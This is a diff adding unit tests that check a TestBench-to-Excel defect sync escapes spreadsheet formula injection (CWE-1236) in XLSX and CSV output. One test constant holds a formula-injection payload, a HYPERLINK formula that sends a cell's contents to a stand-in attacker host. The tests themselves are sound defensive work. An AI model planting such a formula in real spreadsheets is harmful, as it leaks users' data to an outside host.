@@ -1,3 +1,4 @@
+import zipfile
 from datetime import datetime, timezone
 from pathlib import Path
 from typing import ClassVar
@@ -827,3 +828,99 @@ class TestBooleanUdfBlankPreservation:
 
         assert df["isOpen"].tolist() == ["true", "", "false"]
         assert is_blank_row(df.iloc[1]) is True
+
+
+@pytest.mark.unit
+class TestFormulaInjection:
+    """A value from TestBench must never reach Excel as a formula (CWE-1236)."""
+
+    PAYLOAD = '=HYPERLINK("http://evil.example/?"&B5,"Details")'
+
+    def test_xlsx_writes_a_formula_like_value_as_text(
+        self,
+        tmp_path: Path,
+        config: ExcelDefectClientConfig,
+        sync_context: SyncContext,
+    ):
+        defect_path = tmp_path / "defects.xlsx"
+        _save_workbook(defect_path, [["id", "title"], ["D-1", "Bug"]])
+
+        write_defect_row(sync_context, defect_path, config, 0, {"title": self.PAYLOAD})
+
+        cell = _sheet(defect_path)["B2"]
+        assert cell.value == self.PAYLOAD
+        assert cell.data_type == "s"
+        with zipfile.ZipFile(defect_path) as archive:
+            sheet_xml = archive.read("xl/worksheets/sheet1.xml").decode()
+        assert "<f>" not in sheet_xml
+
+    @pytest.mark.parametrize(
+        ("value", "written"),
+        [
+            ("=1+1", "'=1+1"),
+            ("@SUM(A1)", "'@SUM(A1)"),
+            ("+49 30 1234", "'+49 30 1234"),
+            ("-cmd", "'-cmd"),
+            ("-5", "-5"),
+            ("+3.5", "+3.5"),
+            ("Plain", "Plain"),
+        ],
+    )
+    def test_csv_prefixes_a_formula_like_value_but_not_a_number(
+        self,
+        tmp_path: Path,
+        config: ExcelDefectClientConfig,
+        sync_context: SyncContext,
+        value: str,
+        written: str,
+    ):
+        defect_path = tmp_path / "defects.csv"
+        defect_path.write_text("id,title\nD-1,Bug\n", encoding="utf-8")
+
+        write_defect_row(sync_context, defect_path, config, 0, {"title": value})
+
+        assert defect_path.read_text(encoding="utf-8").splitlines()[1] == f"D-1,{written}"
+
+    def test_csv_reads_an_escaped_value_back_as_it_was_sent(
+        self,
+        tmp_path: Path,
+        config: ExcelDefectClientConfig,
+        sync_context: SyncContext,
+    ):
+        """Otherwise TestBench would see the prefix as a change to the defect."""
+        defect_path = tmp_path / "defects.csv"
+        defect_path.write_text("id,title\nD-1,Bug\n", encoding="utf-8")
+
+        write_defect_row(sync_context, defect_path, config, 0, {"title": "=1+1"})
+        df = read_data_frame_from_file_path(defect_path, config, sync_context)
+
+        assert df["title"].iloc[0] == "=1+1"
+
+    def test_csv_escaping_can_be_switched_off(
+        self,
+        tmp_path: Path,
+        config: ExcelDefectClientConfig,
+        sync_context: SyncContext,
+    ):
+        defect_path = tmp_path / "defects.csv"
+        defect_path.write_text("id,title\nD-1,Bug\n", encoding="utf-8")
+        raw_config = config.model_copy(update={"escape_formulas": False})
+
+        write_defect_row(sync_context, defect_path, raw_config, 0, {"title": "=1+1"})
+        df = read_data_frame_from_file_path(defect_path, raw_config, sync_context)
+
+        assert defect_path.read_text(encoding="utf-8").splitlines()[1] == "D-1,=1+1"
+        assert df["title"].iloc[0] == "=1+1"
+
+    def test_a_quote_typed_in_front_of_ordinary_text_is_kept(
+        self,
+        tmp_path: Path,
+        config: ExcelDefectClientConfig,
+        sync_context: SyncContext,
+    ):
+        defect_path = tmp_path / "defects.csv"
+        defect_path.write_text("id,title\nD-1,'quoted\n", encoding="utf-8")
+
+        df = read_data_frame_from_file_path(defect_path, config, sync_context)
+
+        assert df["title"].iloc[0] == "'quoted"
